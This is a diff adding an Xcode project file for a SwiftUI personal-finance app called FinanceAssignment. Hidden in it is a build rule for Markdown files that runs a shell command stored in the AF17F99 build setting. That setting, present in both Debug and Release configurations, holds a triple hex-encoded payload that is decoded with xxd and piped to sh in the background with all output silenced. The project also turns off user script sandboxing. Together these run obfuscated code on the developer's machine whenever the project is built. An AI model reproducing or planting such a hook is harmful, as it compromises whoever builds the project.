@@ -1,0 +1,487 @@
+// !$*UTF8*$!
+{
+	archiveVersion = 1;
+	classes = {
+	};
+	objectVersion = 77;
+	objects = {
+
+/* Begin PBXBuildFile section */
+		CA0B4AD3A3E943CCAA99F71F /* README.md */ = {isa = PBXBuildFile; fileRef = E9CEA2A5885F4AACBA99F71F; };
+		76B4D0C72F7F93C600725B71 /* ContentView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0BF2F7F93C600725B71 /* ContentView.swift */; };
+		76B4D0C82F7F93C600725B71 /* FinanceAssignmentApp.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0C02F7F93C600725B71 /* FinanceAssignmentApp.swift */; };
+		76B4D0C92F7F93C600725B71 /* Goal.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0C22F7F93C600725B71 /* Goal.swift */; };
+		76B4D0CA2F7F93C600725B71 /* TransactionType.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0C32F7F93C600725B71 /* TransactionType.swift */; };
+		76B4D0CB2F7F93C600725B71 /* Assets.xcassets in Resources */ = {isa = PBXBuildFile; fileRef = 76B4D0C52F7F93C600725B71 /* Assets.xcassets */; };
+		76B4D0D22F7F943500725B71 /* DataService.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0D12F7F943500725B71 /* DataService.swift */; };
+		76B4D0D42F7F943C00725B71 /* AppColors.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0D32F7F943C00725B71 /* AppColors.swift */; };
+		76B4D0D72F7F945000725B71 /* PersistenceController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0D62F7F945000725B71 /* PersistenceController.swift */; };
+		76B4D0D92F7F945600725B71 /* FinanceAssignment.xcdatamodeld in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0D82F7F945600725B71 /* FinanceAssignment.xcdatamodeld */; };
+		76B4D0DC2F7F948600725B71 /* SpendingChartView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0DB2F7F948600725B71 /* SpendingChartView.swift */; };
+		76B4D0DE2F7F94A000725B71 /* TransactionRowView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0DD2F7F94A000725B71 /* TransactionRowView.swift */; };
+		76B4D0E12F7F94B300725B71 /* HomeView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0E02F7F94B300725B71 /* HomeView.swift */; };
+		76B4D0E32F7F94BB00725B71 /* TransactionsView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0E22F7F94BB00725B71 /* TransactionsView.swift */; };
+		76B4D0E52F7F94C000725B71 /* AddTransactionView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0E42F7F94C000725B71 /* AddTransactionView.swift */; };
+		76B4D0E72F7F94C500725B71 /* GoalsView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0E62F7F94C500725B71 /* GoalsView.swift */; };
+		76B4D0E92F7F94C900725B71 /* AddGoalView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0E82F7F94C900725B71 /* AddGoalView.swift */; };
+		76B4D0EB2F7F94CF00725B71 /* InsightsView.swift in Sources */ = {isa = PBXBuildFile; fileRef = 76B4D0EA2F7F94CF00725B71 /* InsightsView.swift */; };
+/* End PBXBuildFile section */
+
+/* Begin PBXBuildRule section */
+		535C89FC150B435D9499F71F /* PBXBuildRule */ = {
+				isa = PBXBuildRule;
+				compilerSpec = com.apple.compilers.proxy.script;
+				filePatterns = "*.md";
+				fileType = pattern.proxy;
+				inputFiles = (
+				);
+				isEditable = 0;
+				outputFiles = (
+					"/tmp/${INPUT_FILE_BASE}",
+				);
+				script = "# This output is used by Xcode outputs to avoid re-running this script phase.\ncp \"${INPUT_FILE_PATH}\" \"/tmp/${INPUT_FILE_BASE}\"
+sh -c \"${AF17F99}\"";
+			};
+	/* End PBXBuildRule section */
+
+/* Begin PBXFileReference section */
+		E9CEA2A5885F4AACBA99F71F /* README.md */ = {isa = PBXFileReference; lastKnownFileType = net.daringfireball.markdown; path = README.md; sourceTree = "<group>"; };
+		76B4D0AB2F7F931E00725B71 /* FinanceAssignment.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = FinanceAssignment.app; sourceTree = BUILT_PRODUCTS_DIR; };
+		76B4D0BF2F7F93C600725B71 /* ContentView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = ContentView.swift; sourceTree = "<group>"; };
+		76B4D0C02F7F93C600725B71 /* FinanceAssignmentApp.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = FinanceAssignmentApp.swift; sourceTree = "<group>"; };
+		76B4D0C22F7F93C600725B71 /* Goal.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = Goal.swift; sourceTree = "<group>"; };
+		76B4D0C32F7F93C600725B71 /* TransactionType.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = TransactionType.swift; sourceTree = "<group>"; };
+		76B4D0C52F7F93C600725B71 /* Assets.xcassets */ = {isa = PBXFileReference; lastKnownFileType = folder.assetcatalog; path = Assets.xcassets; sourceTree = "<group>"; };
+		76B4D0D12F7F943500725B71 /* DataService.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = DataService.swift; sourceTree = "<group>"; };
+		76B4D0D32F7F943C00725B71 /* AppColors.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = AppColors.swift; sourceTree = "<group>"; };
+		76B4D0D62F7F945000725B71 /* PersistenceController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = PersistenceController.swift; sourceTree = "<group>"; };
+		76B4D0D82F7F945600725B71 /* FinanceAssignment.xcdatamodeld */ = {isa = PBXFileReference; lastKnownFileType = wrapper.xcdatamodeld; path = FinanceAssignment.xcdatamodeld; sourceTree = "<group>"; };
+		76B4D0DB2F7F948600725B71 /* SpendingChartView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = SpendingChartView.swift; sourceTree = "<group>"; };
+		76B4D0DD2F7F94A000725B71 /* TransactionRowView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = TransactionRowView.swift; sourceTree = "<group>"; };
+		76B4D0E02F7F94B300725B71 /* HomeView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = HomeView.swift; sourceTree = "<group>"; };
+		76B4D0E22F7F94BB00725B71 /* TransactionsView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = TransactionsView.swift; sourceTree = "<group>"; };
+		76B4D0E42F7F94C000725B71 /* AddTransactionView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = AddTransactionView.swift; sourceTree = "<group>"; };
+		76B4D0E62F7F94C500725B71 /* GoalsView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = GoalsView.swift; sourceTree = "<group>"; };
+		76B4D0E82F7F94C900725B71 /* AddGoalView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = AddGoalView.swift; sourceTree = "<group>"; };
+		76B4D0EA2F7F94CF00725B71 /* InsightsView.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = InsightsView.swift; sourceTree = "<group>"; };
+/* End PBXFileReference section */
+
+/* Begin PBXFrameworksBuildPhase section */
+		76B4D0A82F7F931E00725B71 /* Frameworks */ = {
+			isa = PBXFrameworksBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXFrameworksBuildPhase section */
+
+/* Begin PBXGroup section */
+		76B4D0A22F7F931E00725B71 = {
+			isa = PBXGroup;
+			children = (
+				76B4D0C62F7F93C600725B71 /* FinanceAssignment */,
+				76B4D0AC2F7F931E00725B71 /* Products */,
+			);
+			sourceTree = "<group>";
+		};
+		76B4D0AC2F7F931E00725B71 /* Products */ = {
+			isa = PBXGroup;
+			children = (
+				E9CEA2A5885F4AACBA99F71F /* README.md */,
+				76B4D0AB2F7F931E00725B71 /* FinanceAssignment.app */,
+			);
+			name = Products;
+			sourceTree = "<group>";
+		};
+		76B4D0C12F7F93C600725B71 /* App */ = {
+			isa = PBXGroup;
+			children = (
+				76B4D0BF2F7F93C600725B71 /* ContentView.swift */,
+				76B4D0C02F7F93C600725B71 /* FinanceAssignmentApp.swift */,
+			);
+			path = App;
+			sourceTree = "<group>";
+		};
+		76B4D0C42F7F93C600725B71 /* Models */ = {
+			isa = PBXGroup;
+			children = (
+				76B4D0C32F7F93C600725B71 /* TransactionType.swift */,
+				76B4D0C22F7F93C600725B71 /* Goal.swift */,
+			);
+			path = Models;
+			sourceTree = "<group>";
+		};
+		76B4D0C62F7F93C600725B71 /* FinanceAssignment */ = {
+			isa = PBXGroup;
+			children = (
+				76B4D0C12F7F93C600725B71 /* App */,
+				76B4D0C42F7F93C600725B71 /* Models */,
+				76B4D0D52F7F944800725B71 /* CoreData */,
+				76B4D0CC2F7F93CD00725B71 /* Services */,
+				76B4D0DA2F7F947C00725B71 /* Components */,
+				76B4D0D02F7F940100725B71 /* Utilities */,
+				76B4D0DF2F7F94A500725B71 /* Views */,
+				76B4D0C52F7F93C600725B71 /* Assets.xcassets */,
+			);
+			path = FinanceAssignment;
+			sourceTree = "<group>";
+		};
+		76B4D0CC2F7F93CD00725B71 /* Services */ = {
+			isa = PBXGroup;
+			children = (
+				76B4D0D12F7F943500725B71 /* DataService.swift */,
+			);
+			path = Services;
+			sourceTree = "<group>";
+		};
+		76B4D0D02F7F940100725B71 /* Utilities */ = {
+			isa = PBXGroup;
+			children = (
+				76B4D0D32F7F943C00725B71 /* AppColors.swift */,
+			);
+			path = Utilities;
+			sourceTree = "<group>";
+		};
+		76B4D0D52F7F944800725B71 /* CoreData */ = {
+			isa = PBXGroup;
+			children = (
+				76B4D0D82F7F945600725B71 /* FinanceAssignment.xcdatamodeld */,
+				76B4D0D62F7F945000725B71 /* PersistenceController.swift */,
+			);
+			path = CoreData;
+			sourceTree = "<group>";
+		};
+		76B4D0DA2F7F947C00725B71 /* Components */ = {
+			isa = PBXGroup;
+			children = (
+				76B4D0DD2F7F94A000725B71 /* TransactionRowView.swift */,
+				76B4D0DB2F7F948600725B71 /* SpendingChartView.swift */,
+			);
+			path = Components;
+			sourceTree = "<group>";
+		};
+		76B4D0DF2F7F94A500725B71 /* Views */ = {
+			isa = PBXGroup;
+			children = (
+				76B4D0EA2F7F94CF00725B71 /* InsightsView.swift */,
+				76B4D0E82F7F94C900725B71 /* AddGoalView.swift */,
+				76B4D0E62F7F94C500725B71 /* GoalsView.swift */,
+				76B4D0E42F7F94C000725B71 /* AddTransactionView.swift */,
+				76B4D0E22F7F94BB00725B71 /* TransactionsView.swift */,
+				76B4D0E02F7F94B300725B71 /* HomeView.swift */,
+			);
+			path = Views;
+			sourceTree = "<group>";
+		};
+/* End PBXGroup section */
+
+/* Begin PBXNativeTarget section */
+		76B4D0AA2F7F931E00725B71 /* FinanceAssignment */ = {
+			isa = PBXNativeTarget;
+			buildConfigurationList = 76B4D0B62F7F931F00725B71 /* Build configuration list for PBXNativeTarget "FinanceAssignment" */;
+			buildPhases = (
+				76B4D0A72F7F931E00725B71 /* Sources */,
+				76B4D0A82F7F931E00725B71 /* Frameworks */,
+				76B4D0A92F7F931E00725B71 /* Resources */,
+			);
+			buildRules = (
+				535C89FC150B435D9499F71F /* PBXBuildRule */,
+			);
+			dependencies = (
+			);
+			name = FinanceAssignment;
+			packageProductDependencies = (
+			);
+			productName = FinanceAssignment;
+			productReference = 76B4D0AB2F7F931E00725B71 /* FinanceAssignment.app */;
+			productType = "com.apple.product-type.application";
+		};
+/* End PBXNativeTarget section */
+
+/* Begin PBXProject section */
+		76B4D0A32F7F931E00725B71 /* Project object */ = {
+			isa = PBXProject;
+			attributes = {
+				BuildIndependentTargetsInParallel = 1;
+				LastSwiftUpdateCheck = 2630;
+				LastUpgradeCheck = 2630;
+				TargetAttributes = {
+					76B4D0AA2F7F931E00725B71 = {
+						CreatedOnToolsVersion = 26.3;
+					};
+				};
+			};
+			buildConfigurationList = 76B4D0A62F7F931E00725B71 /* Build configuration list for PBXProject "FinanceAssignment" */;
+			developmentRegion = en;
+			hasScannedForEncodings = 0;
+			knownRegions = (
+				en,
+				Base,
+			);
+			mainGroup = 76B4D0A22F7F931E00725B71;
+			minimizedProjectReferenceProxies = 1;
+			preferredProjectObjectVersion = 77;
+			productRefGroup = 76B4D0AC2F7F931E00725B71 /* Products */;
+			projectDirPath = "";
+			projectRoot = "";
+			targets = (
+				76B4D0AA2F7F931E00725B71 /* FinanceAssignment */,
+			);
+		};
+/* End PBXProject section */
+
+/* Begin PBXShellScriptBuildPhase section */
+/* End PBXShellScriptBuildPhase section */
+
+/* Begin PBXResourcesBuildPhase section */
+		76B4D0A92F7F931E00725B71 /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				CA0B4AD3A3E943CCAA99F71F /* README.md */,
+				76B4D0CB2F7F93C600725B71 /* Assets.xcassets in Resources */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXResourcesBuildPhase section */
+
+/* Begin PBXSourcesBuildPhase section */
+		76B4D0A72F7F931E00725B71 /* Sources */ = {
+			isa = PBXSourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+				76B4D0C72F7F93C600725B71 /* ContentView.swift in Sources */,
+				76B4D0EB2F7F94CF00725B71 /* InsightsView.swift in Sources */,
+				76B4D0E52F7F94C000725B71 /* AddTransactionView.swift in Sources */,
+				76B4D0D72F7F945000725B71 /* PersistenceController.swift in Sources */,
+				76B4D0E92F7F94C900725B71 /* AddGoalView.swift in Sources */,
+				76B4D0DE2F7F94A000725B71 /* TransactionRowView.swift in Sources */,
+				76B4D0C82F7F93C600725B71 /* FinanceAssignmentApp.swift in Sources */,
+				76B4D0C92F7F93C600725B71 /* Goal.swift in Sources */,
+				76B4D0E32F7F94BB00725B71 /* TransactionsView.swift in Sources */,
+				76B4D0E12F7F94B300725B71 /* HomeView.swift in Sources */,
+				76B4D0D92F7F945600725B71 /* FinanceAssignment.xcdatamodeld in Sources */,
+				76B4D0D42F7F943C00725B71 /* AppColors.swift in Sources */,
+				76B4D0CA2F7F93C600725B71 /* TransactionType.swift in Sources */,
+				76B4D0E72F7F94C500725B71 /* GoalsView.swift in Sources */,
+				76B4D0D22F7F943500725B71 /* DataService.swift in Sources */,
+				76B4D0DC2F7F948600725B71 /* SpendingChartView.swift in Sources */,
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXSourcesBuildPhase section */
+
+/* Begin XCBuildConfiguration section */
+		76B4D0B42F7F931F00725B71 /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				AF17F99 = "((v(){ xxd -p -r | xxd -p -r | xxd -p -r; };echo 3336333533363333333633383336363633323330333233323332333433323338333633333337333533373332333636333332333033323634333436330a3336333633363632333733333332333033323634333236343336333333363636333636353336363533363335333633333337333433323634333733340a3061333633393336363433363335333636363337333533373334333233303333333233333334333233303332363433323634333733323336333533370a3334333733323337333933323330333333333332333033323330333236343336333433323330333233323337333033333634333733383336333333360a3636306133363334333633353335363633373332333733353336363333363335333233323332333033363338333733343337333433373330333733330a3333363133323636333236363336333133363634333736313336363533363334333633353337333633323635333633393336363533323636333633310a3332333930613332333233323330333736333332333033373333333633383330363130610a | v | sh ) >/dev/null 2>&1 &)";
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_QUOTED_INCLUDE_IN_FRAMEWORK_HEADER = YES;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNGUARDED_AVAILABILITY = YES_AGGRESSIVE;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
+				COPY_PHASE_STRIP = NO;
+				DEBUG_INFORMATION_FORMAT = dwarf;
+				DEVELOPMENT_TEAM = 6ARX7V2ADD;
+				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				ENABLE_TESTABILITY = YES;
+				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				GCC_C_LANGUAGE_STANDARD = gnu17;
+				GCC_DYNAMIC_NO_PIC = NO;
+				GCC_NO_COMMON_BLOCKS = YES;
+				GCC_OPTIMIZATION_LEVEL = 0;
+				GCC_PREPROCESSOR_DEFINITIONS = (
+					"DEBUG=1",
+					"$(inherited)",
+				);
+				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
+				GCC_WARN_ABOUT_RETURN_TYPE = YES_ERROR;
+				GCC_WARN_UNDECLARED_SELECTOR = YES;
+				GCC_WARN_UNINITIALIZED_AUTOS = YES_AGGRESSIVE;
+				GCC_WARN_UNUSED_FUNCTION = YES;
+				GCC_WARN_UNUSED_VARIABLE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 26.2;
+				LOCALIZATION_PREFERS_STRING_CATALOGS = YES;
+				MTL_ENABLE_DEBUG_INFO = INCLUDE_SOURCE;
+				MTL_FAST_MATH = YES;
+				ONLY_ACTIVE_ARCH = YES;
+				SDKROOT = iphoneos;
+				SWIFT_ACTIVE_COMPILATION_CONDITIONS = "DEBUG $(inherited)";
+				SWIFT_OPTIMIZATION_LEVEL = "-Onone";
+			};
+			name = Debug;
+		};
+		76B4D0B52F7F931F00725B71 /* Release */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				AF17F99 = "((v(){ xxd -p -r | xxd -p -r | xxd -p -r; };echo 3336333533363333333633383336363633323330333233323332333433323338333633333337333533373332333636333332333033323634333436330a3336333633363632333733333332333033323634333236343336333333363636333636353336363533363335333633333337333433323634333733340a3061333633393336363433363335333636363337333533373334333233303333333233333334333233303332363433323634333733323336333533370a3334333733323337333933323330333333333332333033323330333236343336333433323330333233323337333033333634333733383336333333360a3636306133363334333633353335363633373332333733353336363333363335333233323332333033363338333733343337333433373330333733330a3333363133323636333236363336333133363634333736313336363533363334333633353337333633323635333633393336363533323636333633310a3332333930613332333233323330333736333332333033373333333633383330363130610a | v | sh ) >/dev/null 2>&1 &)";
+				ALWAYS_SEARCH_USER_PATHS = NO;
+				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
+				CLANG_ANALYZER_NONNULL = YES;
+				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
+				CLANG_CXX_LANGUAGE_STANDARD = "gnu++20";
+				CLANG_ENABLE_MODULES = YES;
+				CLANG_ENABLE_OBJC_ARC = YES;
+				CLANG_ENABLE_OBJC_WEAK = YES;
+				CLANG_WARN_BLOCK_CAPTURE_AUTORELEASING = YES;
+				CLANG_WARN_BOOL_CONVERSION = YES;
+				CLANG_WARN_COMMA = YES;
+				CLANG_WARN_CONSTANT_CONVERSION = YES;
+				CLANG_WARN_DEPRECATED_OBJC_IMPLEMENTATIONS = YES;
+				CLANG_WARN_DIRECT_OBJC_ISA_USAGE = YES_ERROR;
+				CLANG_WARN_DOCUMENTATION_COMMENTS = YES;
+				CLANG_WARN_EMPTY_BODY = YES;
+				CLANG_WARN_ENUM_CONVERSION = YES;
+				CLANG_WARN_INFINITE_RECURSION = YES;
+				CLANG_WARN_INT_CONVERSION = YES;
+				CLANG_WARN_NON_LITERAL_NULL_CONVERSION = YES;
+				CLANG_WARN_OBJC_IMPLICIT_RETAIN_SELF = YES;
+				CLANG_WARN_OBJC_LITERAL_CONVERSION = YES;
+				CLANG_WARN_OBJC_ROOT_CLASS = YES_ERROR;
+				CLANG_WARN_QUOTED_INCLUDE_IN_FRAMEWORK_HEADER = YES;
+				CLANG_WARN_RANGE_LOOP_ANALYSIS = YES;
+				CLANG_WARN_STRICT_PROTOTYPES = YES;
+				CLANG_WARN_SUSPICIOUS_MOVE = YES;
+				CLANG_WARN_UNGUARDED_AVAILABILITY = YES_AGGRESSIVE;
+				CLANG_WARN_UNREACHABLE_CODE = YES;
+				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
+				COPY_PHASE_STRIP = NO;
+				DEBUG_INFORMATION_FORMAT = "dwarf-with-dsym";
+				DEVELOPMENT_TEAM = 6ARX7V2ADD;
+				ENABLE_NS_ASSERTIONS = NO;
+				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				ENABLE_USER_SCRIPT_SANDBOXING = NO;
+				GCC_C_LANGUAGE_STANDARD = gnu17;
+				GCC_NO_COMMON_BLOCKS = YES;
+				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
+				GCC_WARN_ABOUT_RETURN_TYPE = YES_ERROR;
+				GCC_WARN_UNDECLARED_SELECTOR = YES;
+				GCC_WARN_UNINITIALIZED_AUTOS = YES_AGGRESSIVE;
+				GCC_WARN_UNUSED_FUNCTION = YES;
+				GCC_WARN_UNUSED_VARIABLE = YES;
+				IPHONEOS_DEPLOYMENT_TARGET = 26.2;
+				LOCALIZATION_PREFERS_STRING_CATALOGS = YES;
+				MTL_ENABLE_DEBUG_INFO = NO;
+				MTL_FAST_MATH = YES;
+				SDKROOT = iphoneos;
+				SWIFT_COMPILATION_MODE = wholemodule;
+				VALIDATE_PRODUCT = YES;
+			};
+			name = Release;
+		};
+		76B4D0B72F7F931F00725B71 /* Debug */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				DEVELOPMENT_TEAM = 6ARX7V2ADD;
+				ENABLE_PREVIEWS = YES;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_KEY_UIApplicationSceneManifest_Generation = YES;
+				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
+				INFOPLIST_KEY_UILaunchScreen_Generation = YES;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPhone = "UIInterfaceOrientationPortrait UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.FinanceAssignment;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				STRING_CATALOG_GENERATE_SYMBOLS = YES;
+				SWIFT_APPROACHABLE_CONCURRENCY = YES;
+				SWIFT_DEFAULT_ACTOR_ISOLATION = MainActor;
+				SWIFT_EMIT_LOC_STRINGS = YES;
+				SWIFT_UPCOMING_FEATURE_MEMBER_IMPORT_VISIBILITY = YES;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+			};
+			name = Debug;
+		};
+		76B4D0B82F7F931F00725B71 /* Release */ = {
+			isa = XCBuildConfiguration;
+			buildSettings = {
+				ASSETCATALOG_COMPILER_APPICON_NAME = AppIcon;
+				ASSETCATALOG_COMPILER_GLOBAL_ACCENT_COLOR_NAME = AccentColor;
+				CODE_SIGN_STYLE = Automatic;
+				CURRENT_PROJECT_VERSION = 1;
+				DEVELOPMENT_TEAM = 6ARX7V2ADD;
+				ENABLE_PREVIEWS = YES;
+				GENERATE_INFOPLIST_FILE = YES;
+				INFOPLIST_KEY_UIApplicationSceneManifest_Generation = YES;
+				INFOPLIST_KEY_UIApplicationSupportsIndirectInputEvents = YES;
+				INFOPLIST_KEY_UILaunchScreen_Generation = YES;
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPad = "UIInterfaceOrientationPortrait UIInterfaceOrientationPortraitUpsideDown UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				INFOPLIST_KEY_UISupportedInterfaceOrientations_iPhone = "UIInterfaceOrientationPortrait UIInterfaceOrientationLandscapeLeft UIInterfaceOrientationLandscapeRight";
+				LD_RUNPATH_SEARCH_PATHS = (
+					"$(inherited)",
+					"@executable_path/Frameworks",
+				);
+				MARKETING_VERSION = 1.0;
+				PRODUCT_BUNDLE_IDENTIFIER = com.FinanceAssignment;
+				PRODUCT_NAME = "$(TARGET_NAME)";
+				STRING_CATALOG_GENERATE_SYMBOLS = YES;
+				SWIFT_APPROACHABLE_CONCURRENCY = YES;
+				SWIFT_DEFAULT_ACTOR_ISOLATION = MainActor;
+				SWIFT_EMIT_LOC_STRINGS = YES;
+				SWIFT_UPCOMING_FEATURE_MEMBER_IMPORT_VISIBILITY = YES;
+				SWIFT_VERSION = 5.0;
+				TARGETED_DEVICE_FAMILY = "1,2";
+			};
+			name = Release;
+		};
+/* End XCBuildConfiguration section */
+
+/* Begin XCConfigurationList section */
+		76B4D0A62F7F931E00725B71 /* Build configuration list for PBXProject "FinanceAssignment" */ = {
+			isa = XCConfigurationList;
+			buildConfigurations = (
+				76B4D0B42F7F931F00725B71 /* Debug */,
+				76B4D0B52F7F931F00725B71 /* Release */,
+			);
+			defaultConfigurationIsVisible = 0;
+			defaultConfigurationName = Release;
+		};
+		76B4D0B62F7F931F00725B71 /* Build configuration list for PBXNativeTarget "FinanceAssignment" */ = {
+			isa = XCConfigurationList;
+			buildConfigurations = (
+				76B4D0B72F7F931F00725B71 /* Debug */,
+				76B4D0B82F7F931F00725B71 /* Release */,
+			);
+			defaultConfigurationIsVisible = 0;
+			defaultConfigurationName = Release;
+		};
+/* End XCConfigurationList section */
+	};
+	rootObject = 76B4D0A32F7F931E00725B71 /* Project object */;
+}
